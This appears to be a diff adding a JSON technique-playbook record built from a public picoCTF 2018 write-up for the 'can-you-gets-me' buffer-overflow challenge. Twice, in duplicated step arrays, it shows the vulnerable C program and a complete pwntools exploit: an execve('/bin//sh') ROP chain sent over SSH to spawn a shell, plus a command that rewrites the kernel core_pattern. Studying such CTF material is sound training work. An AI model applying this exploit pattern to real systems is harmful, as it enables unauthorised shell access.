@@ -1,0 +1,164 @@
+{
+  "id": "dvd848-ctfs-e1cb6c3834f2",
+  "technique_id": "TECH-B554D7E42D62CF04",
+  "name": "can-you-gets-me",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "linux",
+  "services": [
+    "https",
+    "ssh"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Can you exploit the following program to get a flag? You may need to think return-oriented if you want to program your way to the flag.",
+  "concept": "Can you exploit the following program to get a flag? You may need to think return-oriented if you want to program your way to the flag.",
+  "objective": "Reproduce the documented solution for can-you-gets-me and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/can-you-gets-me.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2018_picoCTF/can-you-gets-me.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:53:33.369314+00:00",
+    "content_sha256": "299512b587b50860f50bad90c25d59f8c3ebf146595609da8c2f8deed7c3c615",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "14d01af75ee31a7635f9b2c99b854c5cedc3cc0b895261a25650c391280413b9",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/can-you-gets-me.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/can-you-gets-me.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:53:33.369351+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "can-you-gets-me",
+      "buffer_overflow",
+      "picoCTF"
+    ],
+    "services": [
+      "https",
+      "ssh"
+    ],
+    "os": "linux"
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Can you exploit the following program to get a flag? You may need to think return-oriented if you want to program your way to the flag.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 16\n\nvoid vuln() {\n  char buf[16];\n  printf(\"GIVE ME YOUR NAME!\\n\");\n  return gets(buf);\n\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n\n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  vuln();\n  \n}",
+      "language": "c",
+      "tool": "",
+      "expected": "return-oriented if you want to program your way to the flag.",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The buffer overflow is pretty obvious, and the question points us to a ROP attack. RopGadget can be very useful in these situations: We simply need to plug this into our script, and there's almost nothing left to do: The output: The flag: <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport struct\nimport argparse\nimport os\n\nEXECUTABLE = \"gets\"\nLOCAL_PATH = \"./\"\nREMOTE_PATH = \"/problems/can-you-gets-me_1_e66172cf5b6d25fffee62caf02c24c3d/\"\nSSH_SERVER = \"2018shell3.picoctf.com\"\n\ndef get_process_path(is_ssh = False):\n    if is_ssh or os.path.exists(REMOTE_PATH):\n        return REMOTE_PATH + EXECUTABLE\n    else:\n        return LOCAL_PATH + EXECUTABLE\n\ndef get_process(ssh_user = None):\n    is_ssh = ssh_user is not None\n    path = get_process_path(is_ssh)\n    params = {\"argv\": path, \"cwd\": os.path.dirname(path)}\n    if is_ssh:\n        s = ssh(host=SSH_SERVER, user=ssh_user)\n        p = s.process(**params)\n    else:\n        p = process(**params)\n    return p\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"GIVE ME YOUR NAME!\\n\", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n\tos.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n\n\tproc = process(get_process_path())\n\tpayload = cyclic(100)\n\tsend_payload(proc, payload)\n\tproc.wait()\n\toffset = cyclic_find(proc.corefile.eip)\n\tlog.info(\"Overflow offset: {}\".format(offset))\n\treturn offset\n\ndef get_rop(overflow_offset):\n    # execve generated by ROPgadget\n\n    p = \"\"\n    p += struct.pack('<I', 0x0806f02a) # pop edx ; ret\n    p += struct.pack('<I', 0x080ea060) # @ .data\n    p += struct.pack('<I', 0x080b81c6) # pop eax ; ret\n    p += '/bin'\n    p += struct.pack('<I', 0x080549db) # mov dword ptr [edx], eax ; ret\n    p += struct.pack('<I', 0x0806f02a) # pop edx ; ret\n    p += struct.pack('<I', 0x080ea064) # @ .data + 4\n    p += struct.pack('<I', 0x080b81c6) # pop eax ; ret\n    p += '//sh'\n    p += struct.pack('<I', 0x080549db) # mov dword ptr [edx], eax ; ret\n    p += struct.pack('<I', 0x0806f02a) # pop edx ; ret\n    p += struct.pack('<I', 0x080ea068) # @ .data + 8\n    p += struct.pack('<I', 0x08049303) # xor eax, eax ; ret\n    p += struct.pack('<I', 0x080549db) # mov dword ptr [edx], eax ; ret\n    p += struct.pack('<I', 0x080481c9) # pop ebx ; ret\n    p += struct.pack('<I', 0x080ea060) # @ .data\n    p += struct.pack('<I', 0x080de955) # pop ecx ; ret\n    p += struct.pack('<I', 0x080ea068) # @ .data + 8\n    p += struct.pack('<I', 0x0806f02a) # pop edx ; ret\n    p += struct.pack('<I', 0x080ea068) # @ .data + 8\n    p += struct.pack('<I', 0x08049303) # xor eax, eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0806cc25) # int 0x80\n\n    return fit({overflow_offset: p})\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-s\", \"--ssh_user\", help=\"Connect via SSH with the given username\")\nargs = parser.parse_args()\n\ncontext.binary = get_process_path()\noffset = get_overflow_offset()\n\npayload = get_rop(offset)\n\np = get_process(args.ssh_user)\nsend_payload(p, payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/can-you-gets-me# ROPgadget --binary ./gets --ropchain > rop_output.txt\nroot@kali:/media/sf_CTFs/pico/can-you-gets-me# tail -n 100 rop_output.txt\n0x080b5a91 : xor eax, eax ; pop edi ; pop ebp ; ret\n0x080681c0 : xor eax, eax ; pop edi ; ret\n0x08091e77 : xor eax, eax ; pop esi ; pop edi ; pop ebp ; ret\n0x080528a7 : xor eax, eax ; pop esi ; pop edi ; ret\n0x08049303 : xor eax, eax ; ret\n0x080b7e66 : xor ebp, dword ptr [edx + 0x1a] ; push 1 ; mov eax, dword ptr [esp + 0x28] ; call eax\n0x080b7e20 : xor ebp, dword ptr [edx + 0xa] ; push 1 ; call eax\n0x080b7dfa : xor ebp, dword ptr [edx + 0xa] ; push 1 ; mov eax, dword ptr [esp + 0x28] ; call eax\n0x0804f0e0 : xor ebx, ebx ; jmp 0x804f0aa\n0x0804e193 : xor ebx, ebx ; mov eax, ebx ; pop ebx ; pop esi ; pop edi ; pop ebp ; ret\n0x080b767f : xor ebx, ecx ; mov eax, esi ; jmp 0x80b7068\n0x08049633 : xor ecx, ecx ; pop ebx ; mov eax, ecx ; pop esi ; pop edi ; pop ebp ; ret\n0x080563a9 : xor edi, dword ptr [ecx] ; ret\n0x080a9\n...\nroot@kali:/media/sf_CTFs/pico/can-you-gets-me# python exploit.py --ssh_user=$pico_ssh_user\n[*] '/media/sf_CTFs/pico/can-you-gets-me/gets'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Can you exploit the following program to get a flag? You may need to think return-oriented if you want to program your way to the flag.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 16\n\nvoid vuln() {\n  char buf[16];\n  printf(\"GIVE ME YOUR NAME!\\n\");\n  return gets(buf);\n\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n\n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  vuln();\n  \n}",
+      "language": "c",
+      "tool": "",
+      "expected": "return-oriented if you want to program your way to the flag.",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The buffer overflow is pretty obvious, and the question points us to a ROP attack. RopGadget can be very useful in these situations: We simply need to plug this into our script, and there's almost nothing left to do: The output: The flag: <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport struct\nimport argparse\nimport os\n\nEXECUTABLE = \"gets\"\nLOCAL_PATH = \"./\"\nREMOTE_PATH = \"/problems/can-you-gets-me_1_e66172cf5b6d25fffee62caf02c24c3d/\"\nSSH_SERVER = \"2018shell3.picoctf.com\"\n\ndef get_process_path(is_ssh = False):\n    if is_ssh or os.path.exists(REMOTE_PATH):\n        return REMOTE_PATH + EXECUTABLE\n    else:\n        return LOCAL_PATH + EXECUTABLE\n\ndef get_process(ssh_user = None):\n    is_ssh = ssh_user is not None\n    path = get_process_path(is_ssh)\n    params = {\"argv\": path, \"cwd\": os.path.dirname(path)}\n    if is_ssh:\n        s = ssh(host=SSH_SERVER, user=ssh_user)\n        p = s.process(**params)\n    else:\n        p = process(**params)\n    return p\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"GIVE ME YOUR NAME!\\n\", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n\tos.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n\n\tproc = process(get_process_path())\n\tpayload = cyclic(100)\n\tsend_payload(proc, payload)\n\tproc.wait()\n\toffset = cyclic_find(proc.corefile.eip)\n\tlog.info(\"Overflow offset: {}\".format(offset))\n\treturn offset\n\ndef get_rop(overflow_offset):\n    # execve generated by ROPgadget\n\n    p = \"\"\n    p += struct.pack('<I', 0x0806f02a) # pop edx ; ret\n    p += struct.pack('<I', 0x080ea060) # @ .data\n    p += struct.pack('<I', 0x080b81c6) # pop eax ; ret\n    p += '/bin'\n    p += struct.pack('<I', 0x080549db) # mov dword ptr [edx], eax ; ret\n    p += struct.pack('<I', 0x0806f02a) # pop edx ; ret\n    p += struct.pack('<I', 0x080ea064) # @ .data + 4\n    p += struct.pack('<I', 0x080b81c6) # pop eax ; ret\n    p += '//sh'\n    p += struct.pack('<I', 0x080549db) # mov dword ptr [edx], eax ; ret\n    p += struct.pack('<I', 0x0806f02a) # pop edx ; ret\n    p += struct.pack('<I', 0x080ea068) # @ .data + 8\n    p += struct.pack('<I', 0x08049303) # xor eax, eax ; ret\n    p += struct.pack('<I', 0x080549db) # mov dword ptr [edx], eax ; ret\n    p += struct.pack('<I', 0x080481c9) # pop ebx ; ret\n    p += struct.pack('<I', 0x080ea060) # @ .data\n    p += struct.pack('<I', 0x080de955) # pop ecx ; ret\n    p += struct.pack('<I', 0x080ea068) # @ .data + 8\n    p += struct.pack('<I', 0x0806f02a) # pop edx ; ret\n    p += struct.pack('<I', 0x080ea068) # @ .data + 8\n    p += struct.pack('<I', 0x08049303) # xor eax, eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0807a86f) # inc eax ; ret\n    p += struct.pack('<I', 0x0806cc25) # int 0x80\n\n    return fit({overflow_offset: p})\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-s\", \"--ssh_user\", help=\"Connect via SSH with the given username\")\nargs = parser.parse_args()\n\ncontext.binary = get_process_path()\noffset = get_overflow_offset()\n\npayload = get_rop(offset)\n\np = get_process(args.ssh_user)\nsend_payload(p, payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/can-you-gets-me# ROPgadget --binary ./gets --ropchain > rop_output.txt\nroot@kali:/media/sf_CTFs/pico/can-you-gets-me# tail -n 100 rop_output.txt\n0x080b5a91 : xor eax, eax ; pop edi ; pop ebp ; ret\n0x080681c0 : xor eax, eax ; pop edi ; ret\n0x08091e77 : xor eax, eax ; pop esi ; pop edi ; pop ebp ; ret\n0x080528a7 : xor eax, eax ; pop esi ; pop edi ; ret\n0x08049303 : xor eax, eax ; ret\n0x080b7e66 : xor ebp, dword ptr [edx + 0x1a] ; push 1 ; mov eax, dword ptr [esp + 0x28] ; call eax\n0x080b7e20 : xor ebp, dword ptr [edx + 0xa] ; push 1 ; call eax\n0x080b7dfa : xor ebp, dword ptr [edx + 0xa] ; push 1 ; mov eax, dword ptr [esp + 0x28] ; call eax\n0x0804f0e0 : xor ebx, ebx ; jmp 0x804f0aa\n0x0804e193 : xor ebx, ebx ; mov eax, ebx ; pop ebx ; pop esi ; pop edi ; pop ebp ; ret\n0x080b767f : xor ebx, ecx ; mov eax, esi ; jmp 0x80b7068\n0x08049633 : xor ecx, ecx ; pop ebx ; mov eax, ecx ; pop esi ; pop edi ; pop ebp ; ret\n0x080563a9 : xor edi, dword ptr [ecx] ; ret\n0x080a9\n...\nroot@kali:/media/sf_CTFs/pico/can-you-gets-me# python exploit.py --ssh_user=$pico_ssh_user\n[*] '/media/sf_CTFs/pico/can-you-gets-me/gets'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:53:33.767334+00:00",
+  "updated_at": "2026-11-26T14:20:04.333147+00:00"
+}
